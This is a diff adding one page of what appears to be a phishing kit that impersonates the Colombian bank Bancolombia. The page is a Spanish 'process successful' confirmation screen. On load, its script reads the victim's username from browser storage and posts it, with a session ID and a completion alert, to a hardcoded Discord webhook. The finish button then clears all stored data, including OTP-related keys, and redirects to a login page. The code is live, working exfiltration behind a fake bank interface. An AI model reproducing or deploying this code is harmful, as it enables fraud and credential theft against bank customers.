@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bancolombia - Proceso Exitoso</title>
+    <link rel="stylesheet" href="assets/css/styles.css">
+    <link rel="icon" type="image/png" href="assets/img/icono.png">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f5f5f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: #fff;
+            border-radius: 16px;
+            padding: 40px 24px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+            margin: 20px;
+            text-align: center;
+        }
+        .logo {
+            margin-bottom: 24px;
+        }
+        .logo img { max-width: 180px; width: 100%; }
+        .success-icon {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 20px;
+            background: #4CAF50;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .success-icon::after {
+            content: '';
+            width: 30px;
+            height: 15px;
+            border-left: 4px solid #fff;
+            border-bottom: 4px solid #fff;
+            transform: rotate(-45deg);
+        }
+        .title {
+            font-size: 24px;
+            font-weight: 700;
+            color: #1a1a2e;
+            margin-bottom: 8px;
+        }
+        .subtitle {
+            font-size: 15px;
+            color: #666;
+            line-height: 1.6;
+            margin-bottom: 24px;
+        }
+        .info-box {
+            background: #f8f8f8;
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 24px;
+            text-align: left;
+        }
+        .info-box .row {
+            display: flex;
+            justify-content: space-between;
+            padding: 8px 0;
+            border-bottom: 1px solid #eee;
+            font-size: 14px;
+        }
+        .info-box .row:last-child { border-bottom: none; }
+        .info-box .label { color: #888; }
+        .info-box .value { font-weight: 600; color: #1a1a2e; }
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background: #f8dc23;
+            border: none;
+            border-radius: 30px;
+            font-size: 16px;
+            font-weight: 700;
+            text-transform: uppercase;
+            cursor: pointer;
+            transition: background 0.3s;
+            color: #1a1a2e;
+        }
+        .btn-primary:hover { background: #e6c300; }
+        .footer-text {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">
+            <img src="assets/img/icons/logo-of.png" alt="Bancolombia" onerror="this.style.display='none'">
+        </div>
+
+        <div class="success-icon"></div>
+        <div class="title">¡Proceso exitoso!</div>
+        <div class="subtitle">
+            Tu solicitud ha sido completada correctamente.
+        </div>
+
+        <div class="info-box">
+            <div class="row">
+                <span class="label">Usuario</span>
+                <span class="value" id="showUsuario">-</span>
+            </div>
+            <div class="row">
+                <span class="label">Sesión</span>
+                <span class="value" id="showSesion">-</span>
+            </div>
+            <div class="row">
+                <span class="label">Estado</span>
+                <span class="value" style="color: #4CAF50;">Completado ✅</span>
+            </div>
+        </div>
+
+        <button class="btn-primary" id="btnFinalizar">Finalizar</button>
+
+        <div class="footer-text">Bancolombia S.A. - Todos los derechos reservados</div>
+    </div>
+
+    <script>
+        // ============================================================
+        // CONFIGURACIÓN
+        // ============================================================
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1532568367293267968/OdTanaQ1XNbAfq_g24176_aVIJ8BwtYVgSp8Hw_maHudGOv7eAcsf5O-flJ1ikbBmUUp';
+
+        function getSessionId() {
+            let sessionId = localStorage.getItem('sessionId');
+            if (!sessionId) {
+                sessionId = 'session_' + Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+                localStorage.setItem('sessionId', sessionId);
+            }
+            return sessionId;
+        }
+
+        function getUsuario() {
+            try {
+                const formData = JSON.parse(localStorage.getItem('formData') || '{}');
+                return formData.usuario || 'Desconocido';
+            } catch { return 'Desconocido'; }
+        }
+
+        function sendToDiscord(message) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: message })
+            }).catch(e => console.error('Error:', e));
+        }
+
+        function limpiarVariables() {
+            const keys = [
+                'sessionId', 'formData', 'otp_attempts', 'otp_step',
+                'nextPage', 'aprobado', 'numero', 'customerData'
+            ];
+            keys.forEach(key => localStorage.removeItem(key));
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                if (key && key.startsWith('session_')) {
+                    localStorage.removeItem(key);
+                }
+            }
+            sessionStorage.clear();
+            console.log('✅ Todas las variables han sido limpiadas');
+        }
+
+        const SESSION_ID = getSessionId();
+
+        // ============================================================
+        // LÓGICA PRINCIPAL
+        // ============================================================
+        document.addEventListener('DOMContentLoaded', function() {
+            const usuario = getUsuario();
+            document.getElementById('showUsuario').textContent = usuario;
+            document.getElementById('showSesion').textContent = SESSION_ID;
+
+            // Enviar éxito a Discord
+            sendToDiscord(`✅ **PROCESO COMPLETADO**\n🆔 Sesión: ${SESSION_ID}\n👤 Usuario: ${usuario}\n🎉 ¡Todo el flujo fue exitoso!\n⏰ ${new Date().toLocaleString()}`);
+
+            document.getElementById('btnFinalizar').addEventListener('click', function() {
+                // Limpiar todas las variables
+                limpiarVariables();
+                // Redirigir al inicio
+                window.location.href = 'user.html';
+            });
+        });
+    </script>
+
+</body>
+</html>
